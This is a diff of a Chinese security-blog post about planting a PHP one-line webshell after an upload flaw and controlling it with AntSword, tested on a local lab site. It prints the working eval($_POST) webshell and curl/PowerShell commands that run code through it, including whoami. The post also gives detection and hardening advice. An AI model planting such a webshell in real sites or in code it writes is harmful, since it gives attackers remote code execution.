@@ -26,7 +26,7 @@
 <meta name="twitter:description" content="上传点打通只是第一步，把 payload 换成一句话木马再用蚁剑接上去，才算真正拿到这个目录的读写和执行。这篇记一遍完整流程，也说清楚它为什么防不住。">
 <meta name="twitter:image" content="https://phantom726.github.io/assets/img/og.png">
 <meta property="article:published_time" content="2026-11-26T00:00:00+08:00">
-<meta property="article:modified_time" content="2026-12-02T00:00:00+08:00">
+<meta property="article:modified_time" content="2026-12-05T00:00:00+08:00">
 <meta property="article:section" content="渗透测试">
 <meta property="article:tag" content="一句话木马">
 <meta property="article:tag" content="蚁剑">
@@ -84,7 +84,7 @@
       "description": "上传点打通只是第一步，把 payload 换成一句话木马再用蚁剑接上去，才算真正拿到这个目录的读写和执行。这篇记一遍完整流程，也说清楚它为什么防不住。",
       "inLanguage": "zh-CN",
       "datePublished": "2026-11-26",
-      "dateModified": "2026-12-02",
+      "dateModified": "2026-12-05",
       "url": "https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html",
       "mainEntityOfPage": {
         "@type": "WebPage",
@@ -101,7 +101,7 @@
       },
       "articleSection": "渗透测试",
       "keywords": "一句话木马, 蚁剑, 文件上传, 后渗透",
-      "wordCount": 747,
+      "wordCount": 764,
       "timeRequired": "PT2M",
       "image": "https://phantom726.github.io/assets/img/og.png"
     },
@@ -178,8 +178,8 @@
         <h1 class="post-title">一句话木马和蚁剑：拿到上传点之后怎么把权限稳住</h1>
         <div class="post-meta">
           <time datetime="2026-11-26">DATE&nbsp;<b>2026-11-26</b></time>
-          <span>UPDATED&nbsp;<b>2026-12-02</b></span>
-          <span>747 字 · 约 2 分钟读完</span>
+          <span>UPDATED&nbsp;<b>2026-12-05</b></span>
+          <span>764 字 · 约 2 分钟读完</span>
           <span>FILE&nbsp;<b>2026-11-26-webshell-antsword.md</b></span>
         </div>
       </div>
@@ -195,21 +195,19 @@
 <div class="code__bar"><span class="code__lang">PHP</span><span class="code__lines">1 行</span></div>
 <pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span> @<span class="hljs-keyword">eval</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&quot;pass&quot;</span>]); <span class="hljs-meta">?&gt;</span></code></pre></div>
 <p>2、拆开看这三部分。$_POST[&quot;pass&quot;] 接收名为 pass 的参数，eval 把参数内容当 PHP 代码执行，@ 压掉报错。所以发什么代码，服务器就执行什么。它小到能塞进图片注释段、能塞进伪装过 Content-Type 的文件里，这就是它流行的原因。</p>
-<p>3、起站点，先用 curl 确认木马活着，别急着开客户端。</p>
-<div class="code" data-lang="BASH" data-lines="1">
-<div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">1 行</span></div>
-<pre><code class="hljs language-bash">php -S 0.0.0.0:8080 -t D:\phpstudy_pro\WWW</code></pre></div>
-<div class="code" data-lang="BASH" data-lines="1">
-<div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">1 行</span></div>
-<pre><code class="hljs language-bash">curl -s -X POST --data <span class="hljs-string">&quot;pass=echo 7*7;&quot;</span> http://127.0.0.1:8080/shell.php</code></pre></div>
+<p>3、在 Windows 物理机 PowerShell 里启动本地站点，先用 curl.exe 确认木马正常响应，再开客户端。</p>
+<div class="code" data-lang="POWERSHELL" data-lines="2">
+<div class="code__bar"><span class="code__lang">POWERSHELL</span><span class="code__lines">2 行</span></div>
+<pre><code class="hljs language-powershell">php <span class="hljs-literal">-S</span> <span class="hljs-number">0.0</span>.<span class="hljs-number">0.0</span>:<span class="hljs-number">8080</span> <span class="hljs-literal">-t</span> <span class="hljs-string">&quot;D:\phpstudy_pro\WWW&quot;</span>
+curl.exe <span class="hljs-literal">-s</span> <span class="hljs-literal">-X</span> POST <span class="hljs-literal">--data</span> <span class="hljs-string">&quot;pass=echo 7*7;&quot;</span> http://<span class="hljs-number">127.0</span>.<span class="hljs-number">0.1</span>:<span class="hljs-number">8080</span>/shell.php</code></pre></div>
 <p>输出：</p>
 <div class="code" data-lang="TEXT" data-lines="1">
 <div class="code__bar"><span class="code__lang">TEXT</span><span class="code__lines">1 行</span></div>
 <pre><code class="hljs language-text">49</code></pre></div>
-<p>4、再要一个身份。</p>
-<div class="code" data-lang="BASH" data-lines="1">
-<div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">1 行</span></div>
-<pre><code class="hljs language-bash">curl -s -X POST --data <span class="hljs-string">&quot;pass=system(&#x27;whoami&#x27;);&quot;</span> http://127.0.0.1:8080/shell.php</code></pre></div>
+<p>4、继续在 Windows 物理机查当前执行账号。</p>
+<div class="code" data-lang="POWERSHELL" data-lines="1">
+<div class="code__bar"><span class="code__lang">POWERSHELL</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs language-powershell">curl.exe <span class="hljs-literal">-s</span> <span class="hljs-literal">-X</span> POST <span class="hljs-literal">--data</span> <span class="hljs-string">&quot;pass=system(&#x27;whoami&#x27;);&quot;</span> http://<span class="hljs-number">127.0</span>.<span class="hljs-number">0.1</span>:<span class="hljs-number">8080</span>/shell.php</code></pre></div>
 <p>输出：</p>
 <div class="code" data-lang="TEXT" data-lines="1">
 <div class="code__bar"><span class="code__lang">TEXT</span><span class="code__lines">1 行</span></div>
@@ -238,7 +236,7 @@
 <p>13、顺手记一条检测思路。一句话木马能变形，比如 $a($b)($_POST[&#39;x&#39;]) 这种拼接、call_user_func(&#39;assert&#39;, ...) 这种回调。所以规则要盯行为：POST 的值进了执行类函数、上传目录里出现 PHP 文件、同一个 IP 对同一个 PHP 文件高频 POST 且参数名固定。</p>
 <h2 id="实验小结">实验小结<a class="h-anchor" href="#实验小结" aria-label="复制这一节的链接" data-anchor="实验小结"></a></h2>
 <p>一句话木马本身没什么技术含量，一行 PHP 而已。它能成事，是因为它前面那些环节都没做：上传点没校验、目录能执行、文件名随便起。</p>
-<p>所以修的时候不要盯着这一行代码改，回头看上传接口和 Web 服务器的配置。防守的落点在配置，不在特征码。</p>
+<p>所以修复的重点要放在上传接口校验和 Web 服务器目录权限配置上，单靠查杀特征码拦不住变形木马。</p>
 </div>
       <aside class="toc" id="toc" aria-label="文章目录"><div class="toc__bar"><span>CONTENTS</span><i id="tocPct">0%</i></div><div class="toc__track"><div class="toc__fill" id="tocFill"></div></div><ul class="toc__list"><li class="lv2"><a href="#实施细节" data-t="实施细节">实施细节</a></li><li class="lv2"><a href="#实验小结" data-t="实验小结">实验小结</a></li></ul></aside>
     </div>
@@ -251,7 +249,7 @@
     </div>
   </div>
 
-  <section class="related"><div class="wrap"><h2 class="related__t">RELATED <i>相关阅读</i></h2><div class="related__grid"><a class="related__item" href="2026-11-25-pikachu-walkthrough.html"><span class="related__cat">渗透测试</span><span class="related__title">皮卡丘靶场通关记录：十二个页面，十二行坏代码</span><span class="related__meta">2026.11.25 · 3 min</span></a><a class="related__item" href="2026-12-01-kali-74-mysql-attack.html"><span class="related__cat">渗透测试</span><span class="related__title">课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍</span><span class="related__meta">2026.12.01 · 3 min</span></a><a class="related__item" href="2026-11-29-vsftpd-smiley.html"><span class="related__cat">渗透测试</span><span class="related__title">笑脸漏洞：vsftpd 2.3.4 里那个真的后门</span><span class="related__meta">2026.11.29 · 2 min</span></a></div></div></section>
+  <section class="related"><div class="wrap"><h2 class="related__t">RELATED <i>相关阅读</i></h2><div class="related__grid"><a class="related__item" href="2026-11-25-pikachu-walkthrough.html"><span class="related__cat">渗透测试</span><span class="related__title">皮卡丘靶场通关记录：十二个页面，十二行坏代码</span><span class="related__meta">2026.11.25 · 4 min</span></a><a class="related__item" href="2026-12-01-kali-74-mysql-attack.html"><span class="related__cat">渗透测试</span><span class="related__title">课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍</span><span class="related__meta">2026.12.01 · 3 min</span></a><a class="related__item" href="2026-11-29-vsftpd-smiley.html"><span class="related__cat">渗透测试</span><span class="related__title">笑脸漏洞：vsftpd 2.3.4 里那个真的后门</span><span class="related__meta">2026.11.29 · 2 min</span></a></div></div></section>
 
 </main>
 
